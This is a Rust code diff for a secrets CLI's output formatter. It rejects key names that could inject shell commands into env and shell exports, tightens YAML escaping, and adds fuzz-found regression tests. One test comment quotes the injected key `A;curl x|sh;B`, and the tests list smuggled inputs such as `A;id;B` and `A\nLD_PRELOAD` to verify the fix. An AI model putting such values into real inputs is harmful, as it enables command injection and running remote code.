@@ -38,6 +38,8 @@ use std::collections::BTreeMap;
 use std::fmt::{self, Write as _};
 use std::str::FromStr;
 
+use crate::keyname;
+
 /// Why a secret set could not be rendered.
 #[derive(Debug, Clone, PartialEq, Eq, thiserror::Error)]
 #[non_exhaustive]
@@ -55,6 +57,18 @@ pub enum FormatError {
         code: u32,
         /// The format that rejected it.
         format: &'static str,
+    },
+    /// A key was not a valid key name. The server enforces the same grammar,
+    /// so a key outside it means the export did not come from a server
+    /// keeping its contract. The key is shown escaped, so a control character
+    /// in it reaches the terminal as text.
+    #[error(
+        "the export holds the key {key:?}, which is not a valid key name; \
+         refusing to write any of it"
+    )]
+    InvalidKey {
+        /// The key, escaped by `Debug` when displayed.
+        key: String,
     },
     /// The requested format name was not recognised.
     #[error("unknown output format `{0}`")]
@@ -113,17 +127,29 @@ impl FromStr for OutputFormat {
 /// order is key order, so the same input always produces byte-identical output.
 /// That is what makes `prk secrets download | diff` meaningful.
 ///
-/// The result always ends with a newline.
+/// Every line of the result ends with a newline. An empty set is an empty
+/// document, except in `json`, where it is `{}`.
+///
+/// Every key must pass [`keyname::validate`], in every format. The `env` and
+/// `shell` formats write a key unquoted -- it is part of the syntax the
+/// consumer parses or executes -- and the keys arrive from the server, so a key
+/// outside the grammar is refused here rather than trusted to be harmless. The
+/// quoted formats refuse it too, so that no format is a way round the check.
 ///
 /// # Errors
 ///
-/// Returns [`FormatError::UnrepresentableControl`] if a value cannot be encoded
-/// in the target format. Nothing is written in that case -- a partial file is
+/// Returns [`FormatError::InvalidKey`] for a key that is not a valid key name,
+/// and [`FormatError::UnrepresentableControl`] if a value cannot be encoded in
+/// the target format. Nothing is written in either case -- a partial file is
 /// worse than no file.
 pub fn render(
     format: OutputFormat,
     secrets: &BTreeMap<String, String>,
 ) -> Result<String, FormatError> {
+    if let Some(key) = secrets.keys().find(|key| keyname::validate(key).is_err()) {
+        return Err(FormatError::InvalidKey { key: key.clone() });
+    }
+
     match format {
         OutputFormat::Json => Ok(render_json(secrets)),
         OutputFormat::Shell => {
@@ -154,6 +180,9 @@ fn join_lines(lines: impl Iterator<Item = String>) -> String {
 }
 
 /// Renders one `KEY="value"` line for a `.env` file.
+///
+/// The key is written as given, unquoted; [`render`] checks every key against
+/// [`keyname::validate`] before it calls this.
 ///
 /// # Errors
 ///
@@ -188,8 +217,10 @@ pub fn env_line(key: &str, value: &str) -> Result<String, FormatError> {
 
 /// Renders one `export KEY='value'` line.
 ///
-/// Total for any input: single quotes suppress every shell metacharacter, and
-/// an embedded `'` is emitted as `'\''` -- close, escaped quote, reopen.
+/// Total for any value: single quotes suppress every shell metacharacter, and
+/// an embedded `'` is emitted as `'\''` -- close, escaped quote, reopen. The
+/// key is written as given, unquoted; [`render`] checks every key against
+/// [`keyname::validate`] before it calls this.
 pub fn shell_line(key: &str, value: &str) -> String {
     format!("export {key}={}", single_quote(value))
 }
@@ -219,8 +250,11 @@ pub fn yaml_line(key: &str, value: &str) -> String {
 
 /// Renders a YAML double-quoted scalar.
 ///
-/// Unlike the `env` format, YAML's double-quoted style defines a hexadecimal
-/// escape, so every control character is representable and this cannot fail.
+/// Unlike the `env` format, YAML's double-quoted style defines hexadecimal
+/// escapes, so every character is representable and this cannot fail.
+///
+/// A character is written raw only when YAML 1.2 and YAML 1.1 readers both
+/// read it back as itself; see [`yaml_needs_escape`].
 pub fn double_quote_yaml(value: &str) -> String {
     let mut out = String::with_capacity(value.len() + 2);
     out.push('"');
@@ -231,16 +265,39 @@ pub fn double_quote_yaml(value: &str) -> String {
             '\n' => out.push_str("\\n"),
             '\r' => out.push_str("\\r"),
             '\t' => out.push_str("\\t"),
-            c if u32::from(c) < 0x20 || c == '\u{7f}' => {
+            c if yaml_needs_escape(c) => {
                 let code = u32::from(c);
                 // Writing into a String is infallible.
-                let _ = write!(out, "\\x{code:02x}");
+                let _ = if code <= 0xFF {
+                    write!(out, "\\x{code:02x}")
+                } else {
+                    write!(out, "\\u{code:04x}")
+                };
             }
             c => out.push(c),
         }
     }
     out.push('"');
     out
+}
+
+/// Whether a character must be escaped inside a YAML double-quoted scalar.
+///
+/// Two rules, one for each YAML version a consumer might read with:
+///
+/// - **YAML 1.2** accepts only printable characters in a stream. It refuses
+///   the C0 controls, DEL, the C1 controls other than U+0085, U+FFFE and
+///   U+FFFF, and U+FEFF is a byte order mark that may not appear in a scalar.
+/// - **YAML 1.1** reads U+0085, U+2028 and U+2029 as line breaks, which a
+///   double-quoted scalar folds into a space: the value changes with no error.
+///
+/// Every other character is written raw, so ordinary non-ASCII text stays
+/// readable.
+fn yaml_needs_escape(ch: char) -> bool {
+    let code = u32::from(ch);
+    code < 0x20
+        || (0x7F..=0x9F).contains(&code)
+        || matches!(code, 0x2028 | 0x2029 | 0xFEFF | 0xFFFE | 0xFFFF)
 }
 
 /// Renders a JSON object with sorted keys and a trailing newline.
@@ -392,6 +449,23 @@ mod tests {
     }
 
     #[test]
+    fn yaml_escapes_every_character_a_yaml_reader_refuses_or_folds() {
+        // Found by the `render` fuzz target. YAML 1.2 refuses a stream holding
+        // a raw C1 control, U+FEFF inside a scalar, U+FFFE or U+FFFF, and YAML
+        // 1.1 reads a raw U+0085, U+2028 or U+2029 as a line break, which a
+        // double-quoted scalar folds into a space.
+        assert_eq!(double_quote_yaml("a\u{88}b"), r#""a\x88b""#);
+        assert_eq!(double_quote_yaml("\u{85}\u{9f}"), r#""\x85\x9f""#);
+        assert_eq!(double_quote_yaml("\u{2028}\u{2029}"), r#""\u2028\u2029""#);
+        assert_eq!(double_quote_yaml("\u{feff}\u{fffe}\u{ffff}"), r#""\ufeff\ufffe\uffff""#);
+        // Printable characters on either side of those stay raw.
+        assert_eq!(
+            double_quote_yaml("~\u{a0}é\u{2027}\u{fffd}🔑"),
+            "\"~\u{a0}é\u{2027}\u{fffd}🔑\""
+        );
+    }
+
+    #[test]
     fn json_output_is_sorted_and_deterministic() {
         let secrets = map(&[("Z", "1"), ("A", "2"), ("M", "3")]);
         let out = render(OutputFormat::Json, &secrets).unwrap();
@@ -451,6 +525,31 @@ mod tests {
             "toml".parse::<OutputFormat>(),
             Err(FormatError::UnknownFormat("toml".to_owned()))
         );
+    }
+
+    #[test]
+    fn render_refuses_a_key_that_is_not_a_key_name() {
+        // Found by the `render` fuzz target. Keys come from the server, and
+        // `env` and `shell` write them unquoted, so a key such as
+        // `A;curl x|sh;B` became a command in `eval "$(prk secrets download
+        // --format shell)"`. Every format refuses, so no format is the one a
+        // hostile server can reach through.
+        for key in ["", "A B", "A;id;B", "A\nLD_PRELOAD", "1A", "A=B", "A'B"] {
+            let secrets = map(&[(key, "v"), ("FINE", "v")]);
+            for format in OutputFormat::ALL {
+                assert!(
+                    matches!(render(format, &secrets), Err(FormatError::InvalidKey { .. })),
+                    "{format} rendered the key {key:?}"
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn an_empty_set_renders_as_an_empty_document_except_in_json() {
+        for format in [OutputFormat::Env, OutputFormat::Shell, OutputFormat::Yaml] {
+            assert_eq!(render(format, &BTreeMap::new()).unwrap(), "", "{format}");
+        }
     }
 
     #[test]
